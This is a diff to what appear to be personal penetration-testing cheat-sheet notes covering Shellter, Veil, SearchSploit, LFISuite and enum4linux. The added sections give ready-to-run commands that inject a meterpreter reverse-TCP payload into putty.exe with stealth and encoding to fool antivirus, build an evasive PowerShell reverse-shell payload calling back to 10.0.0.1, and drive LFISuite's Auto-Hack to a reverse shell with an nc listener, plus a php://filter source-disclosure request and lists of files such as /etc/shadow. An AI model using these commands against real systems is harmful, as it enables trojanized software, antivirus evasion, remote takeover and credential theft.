@@ -1,5 +1,42 @@
 nikto, nessus scanner
-passanti > veil, empire, shellter, the fat rat
+
+Shellter
+What it does: Shellter puts harmful code (shellcode) inside a normal Windows program. The program still works, but it also runs the hidden code. It is used to test if antivirus can be fooled .
+
+Key commands:
+
+Command	What it does
+shellter	Starts the tool
+-f <file>	Chooses the normal program to modify
+-p <payload>	Chooses the harmful code to inject
+--lhost / --port	Sets the address to connect back to
+--stealth	Turns on hiding mode
+--encode	Encodes the code to hide it
+Example:
+
+bash
+shellter -f putty.exe -p meterpreter_reverse_tcp --lhost 192.168.1.100 --port 4444 --stealth --encode
+This command modifies putty.exe. When someone runs it, the program works normally but also connects back to the address you set .
+---------------------------------------
+Veil
+What it does: Veil creates harmful files in many languages (PowerShell, Python, C#, Go, etc.). It uses encoding and tricks to help the file avoid antivirus detection .
+
+Key commands:
+
+Command	What it does
+veil	Starts the interactive menu
+-t Evasion	Chooses the payload tool
+--list-payloads	Shows all available payloads
+-p <payload>	Chooses a specific payload
+--ip / --port	Sets the address to connect back to
+-o <name>	Names the output file
+Example:
+
+bash
+veil -t Evasion -p powershell/meterpreter/rev_tcp --ip 10.0.0.1 --port 4444 -o my_payload
+This creates a PowerShell payload that connects back to 10.0.0.1 on port 4444. The file is saved in /var/lib/veil/output/ .
+
+-----------------------------------
 
 SearchSploit
 What is SearchSploit?
@@ -35,41 +72,77 @@ nano <exploit_file>
 # Run exploit
 python3 <exploit_file>
 
+-----------------------------------------
+
 LFISuite
-Basic Usage
+Purpose: An automated Local File Inclusion (LFI) vulnerability scanner and exploitation tool. It can detect LFI flaws in web applications and attempt to escalate file reading into remote code execution (RCE).
+
+Key Commands:
+
+Command	Purpose
+python lfisuite.py	Launch interactive menu
+python3 lfisuite.py	Launch with Python 3 (some versions)
+Select Auto-Hack	Automatically try all attack vectors
+Enter reverseshell	Obtain reverse shell after getting LFI shell
+Example:
+
+bash
+# Start the tool
 python lfisuite.py
 
-Target Example
+# Target example (entered within the tool)
 http://target.com/index.php?page=
+
+# After selecting Auto-Hack, the tool automatically tries:
+# /proc/self/environ, php://filter, php://input, access logs, etc.
+
+# After obtaining LFI shell, enter:
+reverseshell
+# Requires local listener: nc -lvp 4444
+LFISuite supports 8 attack vectors: /proc/self/environ, php://filter, php://input, /proc/self/fd, access log poisoning, phpinfo(), data://, expect://. Auto-Hack mode will try these vectors in sequence until one succeeds.
 
 Common Modules
 Module	Purpose	Expected Result
-Auto Detect	Detect OS & Traversal	Linux / Windows
-File Read	Read Sensitive Files	/etc/passwd, win.ini, Config Files
-PHP Filter	Read PHP Source	Source Code Disclosure
+Auto Detect	Detect OS and traversal capability	Linux / Windows
+File Read	Read sensitive files	/etc/passwd, win.ini, config files
+PHP Filter	Read PHP source code	Source code disclosure
 Log Poisoning	Attempt LFI → RCE	Web Shell / RCE
 Session Poisoning	Attempt LFI → RCE	Web Shell / RCE
-Payload Generator	Generate LFI Payloads	Working Traversal Payload
+Payload Generator	Generate LFI payloads	Working traversal payload
 Common Files
-Linux
+Linux:
+
+text
 /etc/passwd
 /etc/shadow
 /etc/hosts
 /etc/apache2/apache2.conf
 /var/log/apache2/access.log
+Windows:
 
-Windows
+text
 C:\Windows\win.ini
 C:\Windows\System32\drivers\etc\hosts
 C:\xampp\apache\logs\access.log
+These paths are used for path traversal testing. If the LFI vulnerability exists, the content of the above files can be read.
 
 Useful PHP Wrappers
 Wrapper	Purpose
-php://filter	Read PHP Source
-php://input	POST Injection
-data://	Inline Payload
-expect://	Command Execution (Rare)
+php://filter	Read PHP source code (base64 encoding bypasses direct execution)
+php://input	POST injection, execute PHP code in request body
+data://	Inline payload, execute code directly in URL
+expect://	Command execution (rare, requires extension support)
+Example (reading PHP source code with php://filter):
 
+bash
+# Request
+http://target.com/index.php?page=php://filter/convert.base64-encode/resource=index.php
+
+# The returned base64 string, after decoding, is the source code of index.php
+echo "PD9waHA..." | base64 -d
+php://filter is the most commonly used wrapper because it allows reading PHP source code without executing it. php://input combined with POST requests can directly execute code. data:// and expect:// are less commonly used due to configuration restrictions.
+
+---------------------------------
 enum4linux
 What is enum4linux?
 enum4linux is an SMB enumeration tool used to gather information from Windows systems over SMB (ports 139/445). It combines several SMB/RPC enumeration techniques into a single tool.
